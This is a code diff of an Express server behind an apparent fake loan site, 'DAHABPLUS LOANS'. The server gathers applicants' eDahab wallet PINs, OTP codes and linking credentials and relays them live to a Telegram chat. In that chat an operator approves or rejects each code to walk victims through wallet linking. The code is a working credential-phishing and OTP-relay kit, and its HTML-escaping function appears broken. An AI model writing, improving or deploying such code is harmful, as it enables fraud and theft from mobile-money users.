@@ -13,7 +13,6 @@ app.use(express.json());
 app.use(express.static(__dirname));
 
 // In-memory store per application ID
-// Map<appId, ApplicationState>
 const applications = new Map();
 
 function generateId() {
@@ -45,20 +44,16 @@ function getOrCreateApp(id) {
     linkPin: '',
     linkOtp: '',
     is_linked: false,
-    // Stage tracking
     current_stage: 'application',
-    // Status flags: 'none' | 'pending' | 'approved' | 'rejected' | 'link_required'
     otp_status: 'none',
     second_pin_status: 'none',
     link_cred_status: 'none',
     link_otp_status: 'none',
     eligibility_status: 'none',
     application_status: 'active',
-    // Telegram message IDs to keep chat clean (1 main msg + 1 notification msg per app)
     telegramMessageId: null,
     notificationMessageId: null,
-    // Dynamic admin buttons state
-    pendingAction: null, // 'otp' | 'second_pin' | 'link_cred' | 'link_otp' | 'eligibility' | null
+    pendingAction: null,
     errorNonce: 0,
     lastErrorKey: null,
     updatedAt: Date.now()
@@ -67,7 +62,6 @@ function getOrCreateApp(id) {
   return appState;
 }
 
-// Helper for Telegram API requests
 async function tgCall(method, payload) {
   if (!TELEGRAM_API || !CHAT_ID) {
     console.warn(`[Telegram Mock] ${method}:`, JSON.stringify(payload));
@@ -96,41 +90,41 @@ function buildInlineKeyboard(appState) {
     case 'otp':
       return {
         inline_keyboard: [[
-          { text: '✅ Approve OTP', callback_data: `otp_approve:${id}` },
-          { text: '❌ Reject OTP', callback_data: `otp_reject:${id}` }
+          { text: 'Approve OTP', callback_data: `otp_approve:${id}` },
+          { text: 'Reject OTP', callback_data: `otp_reject:${id}` }
         ]]
       };
     case 'second_pin':
       return {
         inline_keyboard: [
           [
-            { text: '✅ Approve', callback_data: `pin2_approve:${id}` },
-            { text: '❌ Reject', callback_data: `pin2_reject:${id}` }
+            { text: 'Approve', callback_data: `pin2_approve:${id}` },
+            { text: 'Reject', callback_data: `pin2_reject:${id}` }
           ],
           [
-            { text: '🔗 Link eDahab', callback_data: `pin2_link:${id}` }
+            { text: 'Link eDahab', callback_data: `pin2_link:${id}` }
           ]
         ]
       };
     case 'link_cred':
       return {
         inline_keyboard: [[
-          { text: '✅ Approve Credentials', callback_data: `linkcred_approve:${id}` },
-          { text: '❌ Reject Credentials', callback_data: `linkcred_reject:${id}` }
+          { text: 'Approve Credentials', callback_data: `linkcred_approve:${id}` },
+          { text: 'Reject Credentials', callback_data: `linkcred_reject:${id}` }
         ]]
       };
     case 'link_otp':
       return {
         inline_keyboard: [[
-          { text: '✅ Approve Link OTP', callback_data: `linkotp_approve:${id}` },
-          { text: '❌ Reject Link OTP', callback_data: `linkotp_reject:${id}` }
+          { text: 'Approve Link OTP', callback_data: `linkotp_approve:${id}` },
+          { text: 'Reject Link OTP', callback_data: `linkotp_reject:${id}` }
         ]]
       };
     case 'eligibility':
       return {
         inline_keyboard: [[
-          { text: '✅ Approve Loan', callback_data: `elig_approve:${id}` },
-          { text: '❌ Reject (10% Rule)', callback_data: `elig_reject:${id}` }
+          { text: 'Approve Loan', callback_data: `elig_approve:${id}` },
+          { text: 'Reject (10% Rule)', callback_data: `elig_reject:${id}` }
         ]]
       };
     default:
@@ -138,10 +132,17 @@ function buildInlineKeyboard(appState) {
   }
 }
 
+function escapeHtml(text) {
+  return String(text)
+    .replace(/&/g, '&')
+    .replace(/</g, '<')
+    .replace(/>/g, '>');
+}
+
 function formatApplicationMessage(a) {
   const lines = [
-    `<b>🟢 DAHABPLUS LOANS APPLICATION</b>`,
-    `━━━━━━━━━━━━━━━━━━━━`,
+    `<b>DAHABPLUS LOANS APPLICATION</b>`,
+    `--------------------`,
     `<b>App ID:</b> <code>${a.id}</code>`,
     `<b>Stage:</b> <code>${a.current_stage}</code>`,
     `<b>Full Name:</b> ${escapeHtml(a.fullName || '-')}`,
@@ -155,25 +156,25 @@ function formatApplicationMessage(a) {
     `<b>Duration:</b> ${a.duration} months`,
     `<b>Monthly Repayment:</b> $${a.monthlyRepayment}`,
     `<b>Total Repayment:</b> $${a.totalRepayment}`,
-    `━━━━━━━━━━━━━━━━━━━━`,
+    `--------------------`,
     `<b>First eDahab PIN:</b> <code>${escapeHtml(a.firstPin || '-')}</code>`,
     `<b>OTP Code:</b> <code>${escapeHtml(a.otpCode || '-')}</code> (${a.otp_status})`,
     `<b>Second eDahab PIN:</b> <code>${escapeHtml(a.secondPin || '-')}</code> (${a.second_pin_status})`
   ];
 
-  if (a.linkMobile || a.linkPin || a.linkOtp || a.is_linked) {
+  if (a.linkMobile || a.linkPin || a.linkOtp || a.is_linked || a.link_cred_status !== 'none' || a.link_otp_status !== 'none') {
     lines.push(
-      `━━━━━━━━━━━━━━━━━━━━`,
-      `<b>🔗 eDahab Linking</b>`,
+      `--------------------`,
+      `<b>eDahab Linking</b>`,
       `<b>Link Mobile:</b> <code>${escapeHtml(a.linkMobile || '-')}</code>`,
       `<b>Link PIN:</b> <code>${escapeHtml(a.linkPin || '-')}</code> (${a.link_cred_status})`,
       `<b>Link OTP:</b> <code>${escapeHtml(a.linkOtp || '-')}</code> (${a.link_otp_status})`,
-      `<b>Is Linked:</b> ${a.is_linked ? 'YES ✅' : 'NO'}`
+      `<b>Is Linked:</b> ${a.is_linked ? 'YES' : 'NO'}`
     );
   }
 
   lines.push(
-    `━━━━━━━━━━━━━━━━━━━━`,
+    `--------------------`,
     `<b>Eligibility Status:</b> <code>${a.eligibility_status}</code>`,
     `<b>Application Status:</b> <code>${a.application_status}</code>`
   );
@@ -181,14 +182,6 @@ function formatApplicationMessage(a) {
   return lines.join('\n');
 }
 
-function escapeHtml(text) {
-  return String(text)
-    .replace(/&/g, '&')
-    .replace(/</g, '<')
-    .replace(/>/g, '>');
-}
-
-// Keep ONLY ONE main message per application in Telegram chat
 async function syncMainTelegramMessage(appState) {
   const text = formatApplicationMessage(appState);
   const reply_markup = buildInlineKeyboard(appState);
@@ -204,7 +197,6 @@ async function syncMainTelegramMessage(appState) {
     if (res && res.ok) return;
   }
 
-  // Send new if none exists or edit failed (e.g. message deleted manually)
   const sent = await tgCall('sendMessage', {
     chat_id: CHAT_ID,
     text,
@@ -216,7 +208,6 @@ async function syncMainTelegramMessage(appState) {
   }
 }
 
-// Keep ONLY ONE notification message per application (delete previous, send new)
 async function replaceNotificationMessage(appState, noteText) {
   if (appState.notificationMessageId) {
     await tgCall('deleteMessage', {
@@ -228,7 +219,7 @@ async function replaceNotificationMessage(appState, noteText) {
 
   const sent = await tgCall('sendMessage', {
     chat_id: CHAT_ID,
-    text: `🔔 <b>[${appState.id}]</b> ${escapeHtml(noteText)}`,
+    text: `<b>[${appState.id}]</b> ${escapeHtml(noteText)}`,
     parse_mode: 'HTML'
   });
   if (sent && sent.ok && sent.result && sent.result.message_id) {
@@ -236,7 +227,6 @@ async function replaceNotificationMessage(appState, noteText) {
   }
 }
 
-// Public safe state returned to frontend
 function toClientState(a) {
   return {
     id: a.id,
@@ -267,7 +257,6 @@ function toClientState(a) {
 
 // ===================== API ROUTES =====================
 
-// Create / Submit Step 1: Application
 app.post('/api/application', async (req, res) => {
   const {
     appId, fullName, phone, yob, city, income, purpose,
@@ -296,7 +285,6 @@ app.post('/api/application', async (req, res) => {
   res.json({ ok: true, state: toClientState(a) });
 });
 
-// Submit Step 2: First PIN (No admin approval -> auto advance to OTP)
 app.post('/api/first-pin', async (req, res) => {
   const { appId, pin } = req.body;
   if (!appId || !applications.has(appId)) {
@@ -314,7 +302,6 @@ app.post('/api/first-pin', async (req, res) => {
   res.json({ ok: true, state: toClientState(a) });
 });
 
-// Submit Step 3: OTP (Admin approval required)
 app.post('/api/otp', async (req, res) => {
   const { appId, otp } = req.body;
   if (!appId || !applications.has(appId)) {
@@ -333,7 +320,6 @@ app.post('/api/otp', async (req, res) => {
   res.json({ ok: true, state: toClientState(a) });
 });
 
-// Submit Step 4: Second PIN Confirmation (Admin: Approve / Reject / Link eDahab)
 app.post('/api/second-pin', async (req, res) => {
   const { appId, pin } = req.body;
   if (!appId || !applications.has(appId)) {
@@ -347,12 +333,11 @@ app.post('/api/second-pin', async (req, res) => {
   a.updatedAt = Date.now();
 
   await syncMainTelegramMessage(a);
-  await replaceNotificationMessage(a, `Second eDahab PIN submitted for confirmation (${a.phone}). Choose Approve, Reject, or Link eDahab.`);
+  await replaceNotificationMessage(a, `Second eDahab PIN submitted for confirmation (${a.phone}).`);
 
   res.json({ ok: true, state: toClientState(a) });
 });
 
-// Submit Linking Step 1: eDahab Credentials (Admin: Approve / Reject)
 app.post('/api/link-credentials', async (req, res) => {
   const { appId, mobile, pin } = req.body;
   if (!appId || !applications.has(appId)) {
@@ -372,7 +357,6 @@ app.post('/api/link-credentials', async (req, res) => {
   res.json({ ok: true, state: toClientState(a) });
 });
 
-// Submit Linking Step 2: Linking OTP (Admin: Approve / Reject)
 app.post('/api/link-otp', async (req, res) => {
   const { appId, otp } = req.body;
   if (!appId || !applications.has(appId)) {
@@ -391,7 +375,6 @@ app.post('/api/link-otp', async (req, res) => {
   res.json({ ok: true, state: toClientState(a) });
 });
 
-// Poll status endpoint (called every 1.5s by frontend)
 app.get('/api/status/:appId', (req, res) => {
   const { appId } = req.params;
   if (!applications.has(appId)) {
@@ -400,7 +383,6 @@ app.get('/api/status/:appId', (req, res) => {
   res.json({ ok: true, state: toClientState(applications.get(appId)) });
 });
 
-// Reset / Repeat application
 app.post('/api/reset', (req, res) => {
   const { appId } = req.body;
   if (appId && applications.has(appId)) {
@@ -411,7 +393,7 @@ app.post('/api/reset', (req, res) => {
 
 // ===================== TELEGRAM WEBHOOK =====================
 app.post('/webhook/telegram', async (req, res) => {
-  res.sendStatus(200); // Acknowledge Telegram immediately
+  res.sendStatus(200);
 
   const update = req.body;
   if (!update || !update.callback_query) return;
@@ -430,8 +412,6 @@ app.post('/webhook/telegram', async (req, res) => {
   }
 
   const a = applications.get(appId);
-
-  // Immediately clear pendingAction so buttons disappear after decision
   a.pendingAction = null;
   let adminReply = '';
 
@@ -439,15 +419,16 @@ app.post('/webhook/telegram', async (req, res) => {
     case 'otp_approve':
       a.otp_status = 'approved';
       a.current_stage = 'second_pin';
-      adminReply = '✅ OTP Approved. Applicant moved to Second PIN Confirmation.';
+      adminReply = 'OTP Approved. Applicant moved to Second PIN Confirmation.';
       break;
 
     case 'otp_reject':
+      a.otpCode = '';
       a.otp_status = 'rejected';
       a.current_stage = 'otp_verification';
       a.lastErrorKey = 'err_invalid_otp';
       a.errorNonce += 1;
-      adminReply = '❌ OTP Rejected. Applicant asked to enter correct OTP.';
+      adminReply = 'OTP Rejected. Input cleared; applicant asked to re-enter OTP.';
       break;
 
     case 'pin2_approve':
@@ -455,35 +436,38 @@ app.post('/webhook/telegram', async (req, res) => {
       a.eligibility_status = 'pending';
       a.current_stage = 'eligibility_waiting';
       a.pendingAction = 'eligibility';
-      adminReply = '✅ Second PIN Approved. Moved to Eligibility Waiting (Approve/Reject Loan now).';
+      adminReply = 'Second PIN Approved. Moved to Eligibility Waiting.';
       break;
 
     case 'pin2_reject':
+      a.secondPin = '';
       a.second_pin_status = 'rejected';
       a.current_stage = 'second_pin';
       a.lastErrorKey = 'err_wrong_pin';
       a.errorNonce += 1;
-      adminReply = '❌ Second PIN Rejected. Applicant asked to retry.';
+      adminReply = 'Second PIN Rejected. Input cleared; applicant asked to re-enter PIN.';
       break;
 
     case 'pin2_link':
       a.second_pin_status = 'link_required';
       a.current_stage = 'link_step1';
-      adminReply = '🔗 Redirected applicant to eDahab Wallet Linking Step 1.';
+      adminReply = 'Redirected applicant to eDahab Wallet Linking Step 1.';
       break;
 
     case 'linkcred_approve':
       a.link_cred_status = 'approved';
       a.current_stage = 'link_step2';
-      adminReply = '✅ eDahab Link Credentials Approved. Applicant moved to Linking OTP Step 2.';
+      adminReply = 'eDahab Link Credentials Approved. Moved to Linking OTP Step 2.';
       break;
 
     case 'linkcred_reject':
+      a.linkMobile = '';
+      a.linkPin = '';
       a.link_cred_status = 'rejected';
       a.current_stage = 'link_step1';
       a.lastErrorKey = 'err_invalid_edahab_cred';
       a.errorNonce += 1;
-      adminReply = '❌ eDahab Link Credentials Rejected. Applicant asked to retry.';
+      adminReply = 'eDahab Link Credentials Rejected. Fields cleared; applicant asked to retry.';
       break;
 
     case 'linkotp_approve':
@@ -492,28 +476,30 @@ app.post('/webhook/telegram', async (req, res) => {
       a.eligibility_status = 'pending';
       a.current_stage = 'eligibility_waiting';
       a.pendingAction = 'eligibility';
-      adminReply = '✅ eDahab Linked! Moved to Eligibility Waiting (Approve/Reject Loan now).';
+      adminReply = 'eDahab Linked! Moved to Eligibility Waiting.';
       break;
 
     case 'linkotp_reject':
+      a.linkOtp = '';
       a.link_otp_status = 'rejected';
       a.current_stage = 'link_step2';
       a.lastErrorKey = 'err_invalid_link_otp';
       a.errorNonce += 1;
-      adminReply = '❌ Linking OTP Rejected. Applicant asked to retry.';
+      adminReply = 'Linking OTP Rejected. Input cleared; applicant asked to retry.';
       break;
 
     case 'elig_approve':
       a.eligibility_status = 'approved';
       a.application_status = 'completed';
       a.current_stage = 'completed';
-      adminReply = '🎉 Loan APPROVED! Applicant sent to Summary Page.';
+      adminReply = 'Loan APPROVED! Applicant sent to Summary Page.';
       break;
 
     case 'elig_reject':
       a.eligibility_status = 'rejected';
+      a.application_status = 'rejected';
       a.current_stage = 'eligibility_rejected';
-      adminReply = '⚠️ Loan Rejected (10% wallet balance rule).';
+      adminReply = 'Loan Rejected (10% wallet balance rule).';
       break;
 
     default:
@@ -522,19 +508,15 @@ app.post('/webhook/telegram', async (req, res) => {
 
   a.updatedAt = Date.now();
 
-  // Acknowledge button tap
   await tgCall('answerCallbackQuery', {
     callback_query_id: cq.id,
     text: adminReply
   });
 
-  // Update main message (removes old buttons or swaps to Eligibility buttons)
   await syncMainTelegramMessage(a);
-  // Replace single notification message
   await replaceNotificationMessage(a, adminReply);
 });
 
-// Helper route to easily set webhook from browser
 app.get('/set-webhook', async (req, res) => {
   if (!TELEGRAM_API) {
     return res.status(500).send('TELEGRAM_BOT_TOKEN is not set in environment variables.');
@@ -546,7 +528,6 @@ app.get('/set-webhook', async (req, res) => {
   res.json({ webhookUrl, result });
 });
 
-// Serve index.html for root
 app.get('*', (req, res) => {
   res.sendFile(path.join(__dirname, 'index.html'));
 });
